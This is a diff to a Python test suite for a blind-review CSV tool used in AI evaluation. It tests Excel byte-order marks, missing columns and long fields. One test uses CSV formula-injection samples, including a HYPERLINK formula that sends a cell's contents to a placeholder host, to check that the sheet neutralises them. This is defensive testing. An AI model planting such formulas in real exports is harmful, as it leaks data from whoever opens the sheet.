@@ -90,9 +90,16 @@ CONTROL_RUN, CANDIDATE_RUN = "run-ctrl-7f3a", "run-cand-9b2c"
 
 
 def _result(
-    run: str, case: int, text: str, *, passes: bool, repeat: int = 1, tone: int | None = None
+    run: str,
+    case: int,
+    text: str,
+    *,
+    passes: bool,
+    repeat: int = 1,
+    tone: int | None = None,
+    material: str | None = None,
 ) -> tuple[EvalResult, JudgeEvidence]:
-    evidence = JudgeEvidence(case_material=f"Customer question number {case}.", artifact=text)
+    evidence = JudgeEvidence(case_material=material or f"Customer question number {case}.", artifact=text)
     scores = [
         RubricScore(
             dim=GROUNDED.name,
@@ -1533,6 +1540,119 @@ def test_a_sheet_filled_in_from_the_top_reads_as_a_random_sample_and_out_of_orde
     _fill(read, labels, [0, 1], label="skip", prefer="")
     skipped = read_labels(labels, read, results).answers
     assert [(a.skipped, a.verdicts, a.prefer) for a in skipped] == [(True, [], None)] * 2
+
+
+def test_a_sheet_saved_by_excel_as_utf_8_reads_as_the_answers_it_holds(tmp_path: Path) -> None:
+    """Excel's "CSV UTF-8" opens the file with a byte-order mark, which hides whichever column is first: the page's
+    first is ``item``."""
+    results, evidence = _campaign(6)
+    read = _draw(results, evidence)
+    labels = tmp_path / "labels.csv"
+    _page_labels(read, [0, 1, 2], labels)
+    as_saved = read_labels(labels, read, results)
+
+    labels.write_text(labels.read_text(encoding="utf-8"), encoding="utf-8-sig")
+
+    assert labels.read_bytes().startswith(b"\xef\xbb\xbfitem,"), "the control: the mark stands before the item column"
+    got = read_labels(labels, read, results)
+    assert (len(got.answers), got.loose, got.unread) == (3, [], [])
+    assert [(a.item, a.verdicts, a.prefer) for a in got.answers] == [
+        (a.item, a.verdicts, a.prefer) for a in as_saved.answers
+    ]
+
+
+def test_a_labels_file_with_no_item_column_is_refused_unless_it_is_an_older_to_label_sheet(tmp_path: Path) -> None:
+    """Without its item no row is on the draw, so every verdict would read as a loose rating and every preference as
+    unread. An older ``to_label.csv`` never had the column, and still reads (the test of it below)."""
+    results, evidence = _campaign(6)
+    read = _draw(results, evidence)
+    labels = tmp_path / "labels.csv"
+    _fill(read, labels, [0, 1])
+    rows = list(csv.DictReader(io.StringIO(labels.read_text(encoding="utf-8"))))
+    with labels.open("w", encoding="utf-8", newline="") as written:
+        writer = csv.DictWriter(written, fieldnames=[c for c in rows[0] if c != "item"], extrasaction="ignore")
+        writer.writeheader()
+        writer.writerows(rows)
+
+    with pytest.raises(ValueError, match=r"labels\.csv lacks the column\(s\) item; save the labels from"):
+        read_labels(labels, read, results)
+
+
+def _spoken(texts: Iterable[str], *, material: str | None = None) -> tuple[list[EvalResult], dict[str, JudgeEvidence]]:
+    """One judged control answer per case, each its own text."""
+    made = [_result(CONTROL_RUN, case, text, passes=True, material=material) for case, text in enumerate(texts)]
+    return [result for result, _ in made], {result.id: read for result, read in made}
+
+
+def test_no_cell_of_the_sheet_starts_as_a_formula_and_every_other_cell_is_the_text_itself(tmp_path: Path) -> None:
+    link = '=HYPERLINK("https://example.org/?"&A1,"open")'
+    texts = {
+        "equals": link,
+        "plus": "+1 to that",
+        "minus": "- a list\n- of two",
+        "at": "@SUM(1,1)",
+        "tab": "\t=1+1",
+        "return": "\r=1+1",
+        "plain": "a reply, of 2 = 1 + 1 parts",
+        "quoted": "'tis a reply",
+    }
+    results, evidence = _spoken(texts.values(), material="=1+1")
+    read = _draw(results, evidence, arms=1)
+
+    rows = list(csv.DictReader(io.StringIO(write_blind_read(tmp_path, read)["blind_read_csv"].read_text("utf-8"))))
+
+    cells = [cell for row in rows for cell in row.values()]
+    assert not [cell for cell in cells if cell[:1] in tuple("=+-@\t\r")]
+    shown = {output.evidence.artifact: row["answer"] for item, row in zip(read.items, rows) for output in item.outputs}
+    assert {row["case_material"] for row in rows} == {"'=1+1"}
+    assert shown[link] == f"'{link}", "a guarded cell is its text behind one apostrophe"
+    for plain in (texts["plain"], texts["quoted"]):
+        assert shown[plain] == plain
+
+
+def test_a_reviewer_s_kept_answers_open_as_text_and_read_back_as_they_were_given(tmp_path: Path) -> None:
+    results, evidence = _campaign(4)
+    read = _draw(results, evidence)
+    reviewer = "@cf/some/reviewer"
+    reasons = ("=1+1", "- keeps the terms", "'=quoted already", "plain")
+    answers = [
+        BlindAnswer(
+            item=item.item,
+            rater=reviewer,
+            made_by="model",
+            reviewer_served_model="@cf/some/reviewer-0613",
+            verdicts=[
+                BlindVerdict(slot=output.slot, dim=GROUNDED.name, score=1, reason=reason) for output in item.outputs
+            ],
+        )
+        for item, reason in zip(read.items, reasons, strict=True)
+    ]
+    kept = tmp_path / "kept.csv"
+    files.keep_reviewed(kept, _with(read, answers), reviewer)
+
+    back = read_labels(kept, read, results).answers
+
+    with kept.open(encoding="utf-8", newline="") as opened:
+        cells = [cell for row in csv.DictReader(opened) for cell in row.values()]
+    assert not [cell for cell in cells if cell[:1] in tuple("=+-@")]
+    assert [(a.item, a.rater, a.reviewer_served_model, a.verdicts) for a in back] == [
+        (a.item, a.rater, a.reviewer_served_model, a.verdicts) for a in answers
+    ]
+
+
+def test_a_sheet_holding_an_answer_longer_than_a_csv_field_s_default_limit_reads_back(tmp_path: Path) -> None:
+    long = "a long reply. " * 10_000
+    results, evidence = _spoken([long, "a short reply"])
+    read = _draw(results, evidence, arms=1)
+    labels = tmp_path / "labels.csv"
+    limit = csv.field_size_limit()
+    assert len(long) > limit, "the control: past what the csv reader takes unless told"
+    labels.write_text(blind_read_csv(read).replace(",,,,,,", ",pass,,,,,"), encoding="utf-8")
+
+    got = read_labels(labels, read, results)
+
+    assert (len(got.answers), got.loose, got.unread) == (2, [], [])
+    assert csv.field_size_limit() == limit, "the process's own limit is left as it was"
 
 
 def test_the_files_a_rung_2_read_wrote_before_answers_said_who_made_them_still_read(tmp_path: Path) -> None:
